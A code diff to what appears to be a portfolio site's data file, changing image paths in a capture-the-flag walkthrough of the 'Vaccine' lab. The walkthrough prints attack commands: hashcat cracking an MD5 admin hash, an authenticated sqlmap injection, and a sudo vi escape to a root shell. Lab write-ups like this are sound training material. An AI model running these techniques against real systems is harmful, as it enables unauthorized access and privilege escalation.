@@ -507,7 +507,7 @@
         difficulty: "Easy",
         tags: ["Web", "SQLi", "PrivEsc"],
         summary: "Full technical walkthrough of Vaccine: anonymous FTP, a cracked ZIP archive, hash cracking, SQL injection in a PHP dashboard, a shell as postgres, and root through a misconfigured sudo rule on vi.",
-        image: "img/vaccine-cover.png",            // your screenshot for the card
+        image: "vaccine.png",            // your screenshot for the card
         links: { repo: "", writeup: "" },
         content: [
           { type: "h", text: "1. Enumeration" },
@@ -518,7 +518,7 @@
             "22/tcp: OpenSSH 8.0p1",
             "80/tcp: Apache httpd 2.4.41, serving a MegaCorp login page"
           ]},
-          { type: "img", src: "img/vaccine-01-nmap.png", alt: "Nmap scan results" },
+          { type: "img", src: "scannmap.png", alt: "Nmap scan results" },
 
           { type: "h", text: "2. Anonymous FTP and the backup archive" },
           { type: "p", text: "Anonymous login on FTP is enabled, so I connected and listed the directory. It contains a password-protected backup.zip, which I downloaded to my machine." },
@@ -532,12 +532,12 @@
           { type: "h", text: "4. Source review and hash cracking" },
           { type: "p", text: "Reviewing the PHP source reveals a hard-coded admin account with an unsalted MD5 hash. I cracked it with hashcat in MD5 mode." },
           { type: "code", text: "hashcat -m 0 2cb42f8734ea607eefed3b70af13bbd3 rockyou.txt\n# recovered: admin : qwerty789" },
-          { type: "img", src: "img/vaccine-02-source.png", alt: "Credentials found in the PHP source" },
+          { type: "img", src: "hashcat.png", alt: "Credentials found in the PHP source" },
 
           { type: "h", text: "5. Authenticated access and SQL injection" },
           { type: "p", text: "The credentials work on the login form and land on dashboard.php, which has a search box. Passing a single quote to the search parameter produces a database error, so the input is not sanitized. I used sqlmap with the authenticated session cookie to confirm the injection and check the backend." },
           { type: "code", text: "sqlmap -u 'http://10.10.10.46/dashboard.php?search=test' --cookie='PHPSESSID=<your-session>' --dbms=postgresql --batch" },
-          { type: "img", src: "img/vaccine-03-sqli.png", alt: "sqlmap confirming the injection" },
+          { type: "img", src: "sqlmap.png", alt: "sqlmap confirming the injection" },
 
           { type: "h", text: "6. Command execution and initial shell" },
           { type: "p", text: "Since the database user can run system commands through PostgreSQL, sqlmap can open an OS shell. From there I started a reverse shell and upgraded it to a fully interactive TTY, which lands me as the postgres user." },
@@ -546,7 +546,7 @@
           { type: "h", text: "7. Privilege escalation via sudo on vi" },
           { type: "p", text: "Checking sudo rights shows that the postgres user can run vi as root on a configuration file without a password. Because vi can spawn a shell, editing that file lets me escape to a root shell." },
           { type: "code", text: "sudo -l\n# (ALL) NOPASSWD: /bin/vi /etc/postgresql/11/main/pg_hba.conf\n\nsudo /bin/vi /etc/postgresql/11/main/pg_hba.conf\n# inside vi:\n:set shell=/bin/sh\n:shell\n\n# root shell\nwhoami\nroot" },
-          { type: "img", src: "img/vaccine-04-root.png", alt: "Root shell and flag" },
+        
 
           { type: "h", text: "Key takeaways" },
           { type: "list", items: [
